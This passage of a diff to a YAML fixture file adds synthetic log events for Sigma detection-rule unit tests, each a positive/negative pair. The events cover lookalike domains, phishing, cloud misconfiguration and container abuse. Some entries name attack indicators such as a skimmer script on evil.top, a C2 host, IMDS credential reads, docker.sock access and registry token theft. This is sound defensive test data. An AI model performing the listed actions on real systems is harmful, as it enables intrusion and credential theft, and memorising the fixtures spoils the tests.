+    log: suricata eve alert="ET TROJAN ICMP Tunneling Large Payload"
       proto="ICMP" src_ip=172.16.20.3
   phase3.5912.negative:
     synthetic: true
@@ -7083,7 +7083,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: suricata eve alert="ET POLICY Domain Fronting" sni="cdn.example.net" 
+    log: suricata eve alert="ET POLICY Domain Fronting" sni="cdn.example.net"
       http_host="c2.evil.example"
   phase3.5913.negative:
     synthetic: true
@@ -7096,130 +7096,130 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: m365 workload=AzureActiveDirectory operation=SignIn 
-      user=alice@contoso.com error_code=500121 status="User declined the 
+    log: m365 workload=AzureActiveDirectory operation=SignIn
+      user=alice@contoso.com error_code=500121 status="User declined the
       authentication"
   phase3.5914.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: m365 workload=AzureActiveDirectory operation=SignIn 
+    log: m365 workload=AzureActiveDirectory operation=SignIn
       user=alice@contoso.com error_code=0 status="Success"
   phase3.5915.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com 
+    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com
       eventName=StopLogging userIdentity=IAMUser user=dev01 src_ip=198.51.100.24
   phase3.5915.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com 
+    log: aws cloudtrail eventSource=cloudtrail.amazonaws.com
       eventName=LookupEvents userIdentity=IAMUser user=soc01 src_ip=10.0.0.5
   phase3.5916.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=s3.amazonaws.com 
-      eventName=DeleteBucketPublicAccessBlock userIdentity=IAMUser user=dev01 
+    log: aws cloudtrail eventSource=s3.amazonaws.com
+      eventName=DeleteBucketPublicAccessBlock userIdentity=IAMUser user=dev01
       src_ip=198.51.100.24
   phase3.5916.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=s3.amazonaws.com eventName=ListBuckets 
+    log: aws cloudtrail eventSource=s3.amazonaws.com eventName=ListBuckets
       userIdentity=IAMUser user=dev01 src_ip=10.0.0.5
   phase3.5917.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin 
-      userIdentity=Root user=root MFAUsed=No src_ip=198.51.100.24 
+    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin
+      userIdentity=Root user=root MFAUsed=No src_ip=198.51.100.24
       raw={"responseElements":{"ConsoleLogin":"Success"}}
   phase3.5917.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin 
-      userIdentity=IAMUser user=alice MFAUsed=Yes src_ip=10.0.0.5 
+    log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin
+      userIdentity=IAMUser user=alice MFAUsed=Yes src_ip=10.0.0.5
       raw={"responseElements":{"ConsoleLogin":"Success"}}
   phase3.5918.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=ec2.amazonaws.com 
-      eventName=ModifySnapshotAttribute userIdentity=IAMUser user=dev01 
-      src_ip=198.51.100.24 
+    log: aws cloudtrail eventSource=ec2.amazonaws.com
+      eventName=ModifySnapshotAttribute userIdentity=IAMUser user=dev01
+      src_ip=198.51.100.24
       raw={"createVolumePermission":{"add":{"items":[{"userId":"999988887777"}]}}}
   phase3.5918.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=ec2.amazonaws.com 
-      eventName=DescribeSnapshots userIdentity=IAMUser user=dev01 
+    log: aws cloudtrail eventSource=ec2.amazonaws.com
+      eventName=DescribeSnapshots userIdentity=IAMUser user=dev01
       src_ip=10.0.0.5
   phase3.5919.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=ec2.amazonaws.com 
-      eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01 
+    log: aws cloudtrail eventSource=ec2.amazonaws.com
+      eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01
       src_ip=198.51.100.24 raw={"cidrIp":"0.0.0.0/0","fromPort":22}
   phase3.5919.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=ec2.amazonaws.com 
-      eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01 
+    log: aws cloudtrail eventSource=ec2.amazonaws.com
+      eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01
       src_ip=10.0.0.5 raw={"cidrIp":"10.0.0.0/8","fromPort":443}
   phase3.5920.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com 
-      eventName=GetSecretValue userIdentity=IAMUser user=dev01 
+    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com
+      eventName=GetSecretValue userIdentity=IAMUser user=dev01
       src_ip=198.51.100.24 raw={"secretId":"prod/db/master"}
   phase3.5920.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com 
-      eventName=GetSecretValue userIdentity=AssumedRole user=eks-app-role 
+    log: aws cloudtrail eventSource=secretsmanager.amazonaws.com
+      eventName=GetSecretValue userIdentity=AssumedRole user=eks-app-role
       src_ip=10.0.0.5
   phase3.5921.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: zeek http host="169.254.169.254" 
+    log: zeek http host="169.254.169.254"
       uri="/latest/meta-data/iam/security-credentials/" method="GET"
   phase3.5921.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: zeek http host="169.254.169.254" uri="/latest/meta-data/instance-id" 
+    log: zeek http host="169.254.169.254" uri="/latest/meta-data/instance-id"
       method="GET"
   phase3.5922.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: yara_match rule=CyberCore_Binary_Padding_Overlay 
+    log: yara_match rule=CyberCore_Binary_Padding_Overlay
       target_file=C:\Temp\padded.exe sha256=deadbeef
   phase3.5922.negative:
     synthetic: true
@@ -7232,7 +7232,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: yara_match rule=CyberCore_Software_Packing_UPX_MPRESS 
+    log: yara_match rule=CyberCore_Software_Packing_UPX_MPRESS
       target_file=C:\Users\Public\upx.exe sha256=deadbeef
   phase3.5923.negative:
     synthetic: true
@@ -7245,7 +7245,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: yara_match rule=CyberCore_Steganography_Appended_PE_In_Image 
+    log: yara_match rule=CyberCore_Steganography_Appended_PE_In_Image
       target_file=C:\Temp\logo.png sha256=deadbeef
   phase3.5924.negative:
     synthetic: true
@@ -7258,7 +7258,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: yara_match rule=CyberCore_Stripped_Or_Reflective_PE 
+    log: yara_match rule=CyberCore_Stripped_Or_Reflective_PE
       target_file=C:\Temp\refl.dll sha256=deadbeef
   phase3.5925.negative:
     synthetic: true
@@ -7271,7 +7271,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: yara_match rule=CyberCore_Embedded_Base64_PE_In_File 
+    log: yara_match rule=CyberCore_Embedded_Base64_PE_In_File
       target_file=C:\Users\Public\dropper.svg sha256=deadbeef
   phase3.5926.negative:
     synthetic: true
@@ -7286,7 +7286,7 @@ events:
     EventID: '13'
     EventData:
       Image: C:\Windows\System32\svchost.exe
-      TargetObject: 
+      TargetObject:
         HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\CapabilityAccessManager\ConsentStore\microphone\NonPackaged\C:#Users#Public#recorder.exe\LastUsedTimeStart
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5927.negative:
@@ -7296,7 +7296,7 @@ events:
     EventID: '13'
     EventData:
       Image: C:\Windows\System32\svchost.exe
-      TargetObject: 
+      TargetObject:
         HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\CapabilityAccessManager\ConsentStore\microphone\NonPackaged\C:#Program
         Files#Google#Chrome#Application#chrome.exe\LastUsedTimeStart
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -7307,7 +7307,7 @@ events:
     EventID: '13'
     EventData:
       Image: C:\Windows\System32\svchost.exe
-      TargetObject: 
+      TargetObject:
         HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\CapabilityAccessManager\ConsentStore\webcam\NonPackaged\C:#Temp#camgrab.exe\LastUsedTimeStart
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5928.negative:
@@ -7317,7 +7317,7 @@ events:
     EventID: '13'
     EventData:
       Image: C:\Windows\System32\svchost.exe
-      TargetObject: 
+      TargetObject:
         HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\CapabilityAccessManager\ConsentStore\webcam\NonPackaged\C:#Users#alice#AppData#Roaming#Zoom#bin#Zoom.exe\LastUsedTimeStart
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5929.positive:
@@ -7343,14 +7343,14 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: silketw provider=Microsoft-Windows-Threat-Intelligence 
+    log: silketw provider=Microsoft-Windows-Threat-Intelligence
       api=NtAllocateVirtualMemory target=lsass.exe src_proc=C:\Temp\loader.exe
   phase3.5930.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: silketw provider=Microsoft-Windows-Kernel-Process event=ProcessStart 
+    log: silketw provider=Microsoft-Windows-Kernel-Process event=ProcessStart
       image=C:\Windows\System32\notepad.exe
   phase3.5931.positive:
     synthetic: true
@@ -7369,7 +7369,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: edr_alert rule=Office_CVE_Exploit event=ExploitGuard_ASR 
+    log: edr_alert rule=Office_CVE_Exploit event=ExploitGuard_ASR
       process=winword.exe
   phase3.5932.negative:
     synthetic: true
@@ -7714,6 +7714,483 @@ events:
     platform: linux
     channel: linux-auditd
     log: 'type=EXECVE msg=audit(1800000000.001:19): argc=2 a0="keepassxc-cli" a1="help"'
+  phase3.5933.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_LOOKALIKE_DOMAIN brand=cybercore domain=cybercore-sso-login.top
+      status=newly_registered
+  phase3.5933.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_DOMAIN_CHECK brand=cybercore domain=cybercore.local
+      status=official_allowlisted
+  phase3.5934.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CT_CERT_LOG issuer=LetsEncrypt cn=cybercore-sso-login.top
+      lookalike_match=true
+  phase3.5934.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CT_CERT_LOG issuer=LetsEncrypt cn=portal.cybercore.local
+      lookalike_match=false
+  phase3.5935.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: PASSIVE_DNS_ANOMALY domain=cybercore-sso-login.top record_type=MX
+      mx_target=mail.cybercore-sso-login.top
+  phase3.5935.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: PASSIVE_DNS_BASELINE domain=cybercore.local record_type=A
+  phase3.5936.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: RDAP_NEW_DOMAIN_ACCESS domain=secure-cybercore-auth.xyz
+      domain_age_days=4 action=dns_lookup
+  phase3.5936.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: RDAP_DOMAIN_BASELINE domain=github.com age_status=aged
+  phase3.5937.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_FEED_MATCH feed=urlhaus threat=malware_download
+      domain=cdn-update-partner.com
+  phase3.5937.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_FEED_SYNC feed=urlhaus status=ok entries=0
+  phase3.5938.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_STAGED_LINK_TARGET url=https://cybercore-sso-login.top/oauth
+      stage_type=credential_harvest
+  phase3.5938.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_LINK_CHECK url=https://cybercore.local/login status=benign
+  phase3.5939.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: REPO_SECRET_EXPOSED provider=github repo=dev-temp/infra
+      secret_type=AWS_ACCESS_KEY_ID state=open
+  phase3.5939.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: REPO_SECRET_SCAN provider=github repo=cybercore/app status=clean
+  phase3.5940.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: EDGE_DNS_PROBE qtype=AXFR zone=cybercore.local src_ip=198.51.100.90
+      status=REFUSED
+  phase3.5940.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: EDGE_DNS_QUERY qtype=A name=www.cybercore.local status=NOERROR
+  phase3.5941.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: WAF_PORT_SWEEP scanner=unknown src_ip=198.51.100.91 ports_probed=64
+      allowlisted=false
+  phase3.5941.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: WAF_PORT_SWEEP scanner=shodan src_ip=66.240.205.34 allowlisted=true
+  phase3.5942.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: HONEYPOT_HIT service=cowrie_ssh action=banner_grab
+      client_fingerprint=SSH-2.0-libssh
+  phase3.5942.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: HONEYPOT_HEALTH service=cowrie_ssh status=running
+  phase3.5943.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: MAIL_GW_PRETEXT_PHISH action=quarantined spf=fail dmarc=fail
+      lure_type=credential_survey
+  phase3.5943.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: MAIL_GW_DELIVERY action=delivered spf=pass dmarc=pass
+  phase3.5944.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: MAIL_GW_RECON_ATTACHMENT action=quarantined filename=Audit_Form.html
+      tracking_beacon=true
+  phase3.5944.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: MAIL_GW_ATTACHMENT_SCAN action=clean filename=report.pdf
+      tracking_beacon=false
+  phase3.5945.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_CREDENTIAL_LEAK source=hibp domain=cybercore.local
+      status=new_exposure
+  phase3.5945.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_CREDENTIAL_CHECK domain=cybercore.local status=no_new_exposure
+  phase3.5946.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOMAIN_PROPERTY_CHANGE domain=cybercore.local field=dmarc
+      authorized=false
+  phase3.5946.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOMAIN_PROPERTY_CHANGE domain=cybercore.local field=dmarc
+      authorized=true
+  phase3.5947.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: APPLIANCE_ENUM_PROBE target=sslvpn path=/remote/login allowlisted=false
+  phase3.5947.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: APPLIANCE_ENUM_PROBE target=sslvpn scanner=qualys allowlisted=true
+  phase3.5948.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: FIRMWARE_VERSION_PROBE target=edge_router uri=/api/v1/system/version
+      allowlisted=false
+  phase3.5948.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: FIRMWARE_VERSION_PROBE target=edge_router scanner=qualys
+      allowlisted=true
+  phase3.5949.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: WAF_SENSITIVE_PATH_SCRAPE path=/.env src_ip=198.51.100.95
+      allowlisted=false
+  phase3.5949.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: WAF_SENSITIVE_PATH_SCRAPE path=/robots.txt scanner=googlebot
+      allowlisted=true
+  phase3.5950.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_DANGLING_CDN_CNAME subdomain=docs.cybercore.local
+      cname=cybercore-docs.azurewebsites.net unclaimed_origin=true
+  phase3.5950.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_DANGLING_CDN_CNAME subdomain=docs.cybercore.local
+      unclaimed_origin=false
+  phase3.5951.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_SCAN_DB_EXPOSURE source=shodan ip=203.0.113.10 port=2375
+      baseline_approved=false
+  phase3.5951.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_SCAN_DB_EXPOSURE source=shodan ip=203.0.113.10 port=443
+      baseline_approved=true
+  phase3.5952.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_ROGUE_DNS_SERVER ns=ns1.cybercore-auth.top lookalike_domain=true
+  phase3.5952.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_DNS_SERVER_CHECK ns=ns1.cybercore.local lookalike_domain=false
+  phase3.5953.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_CLOUD_WEB_SERVICE_ABUSE host=cybercore-login.workers.dev
+      brand_impersonation=true
+  phase3.5953.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_CLOUD_WEB_SERVICE_CHECK host=staging.workers.dev
+      brand_impersonation=false
+  phase3.5954.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_STAGED_MALWARE_UPLOAD
+      url=https://cdn.example.top/CyberCore_VPN_Update.exe brand_lure=true
+  phase3.5954.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_STAGED_MALWARE_CHECK status=clean brand_lure=false
+  phase3.5955.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: WEB_INTEGRITY_DRIVEBY page=https://portal.cybercore.local
+      script=https://evil.top/skimmer.js unauthorized_script=true
+  phase3.5955.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: WEB_INTEGRITY_CHECK page=https://portal.cybercore.local
+      unauthorized_script=false
+  phase3.5956.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_SEO_POISONING_URL query=cybercore_client_download
+      redirect=https://get-cybercore.top/setup.msi malicious_redirect=true
+  phase3.5956.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CTI_SEO_CHECK query=cybercore_client_download malicious_redirect=false
+  phase3.5957.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=create container=escape-lab image=alpine:latest
+      privileged=true host_namespace=true
+  phase3.5957.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=create container=web-app
+      image=docker.io/library/nginx:latest privileged=false
+  phase3.5958.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT type=image action=build image=local-backdoor:v1
+  phase3.5958.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT type=image action=pull
+      image=docker.io/library/nginx:latest
+  phase3.5959.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_CLI_DISCOVERY cmd=docker ps -a && kubectl get pods
+      --all-namespaces
+  phase3.5959.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_RUNTIME_HEALTH status=ok
+  phase3.5960.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: K8S_AUDIT verb=create resource=cronjobs namespace=kube-system
+      name=sync-updater
+  phase3.5960.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: K8S_AUDIT verb=get resource=configmaps namespace=default
+  phase3.5961.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=start container=c2-worker
+      image=untrusted.registry.top/payload:latest trusted_registry=false
+  phase3.5961.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=start container=web-app
+      image=docker.io/library/nginx:latest trusted_registry=true
+  phase3.5962.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=exec_start container=web-app exec_cmd=/bin/sh
+  phase3.5962.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=health_status container=web-app status=healthy
+  phase3.5963.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=commit container=web-app image=corp/web-app:patched
+      implant_commit=true
+  phase3.5963.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=stop container=web-app
+  phase3.5964.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: K8S_AUDIT verb=create resource=clusterrolebindings role=cluster-admin
+      subject=rogue-sa
+  phase3.5964.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: K8S_AUDIT verb=list resource=pods namespace=default
+  phase3.5965.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_API_ACCESS target=/var/run/docker.sock
+  phase3.5965.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_API_CHECK status=denied
+  phase3.5966.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_TOKEN_THEFT source=/root/.docker/config.json
+      token_type=registry_oauth_token
+  phase3.5966.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_AUTH_CHECK status=ok
+  phase3.5967.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_TOKEN_REUSE token_type=service_principal_oauth
+      src_ip=198.51.100.77 anomalous_source=true
+  phase3.5967.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: CONTAINER_TOKEN_REUSE token_type=service_principal_oauth
+      anomalous_source=false
+  phase3.5968.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=oom container=api-worker image=corp/api:v1
+      dos_exhaustion=true
+  phase3.5968.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    log: DOCKER_AUDIT action=die container=api-worker exitCode=0
 version: 1
-description: Synthetic normalized events for Sigma unit tests, including benign 
+description: Synthetic normalized events for Sigma unit tests, including benign
   near misses; not attack-validation evidence.
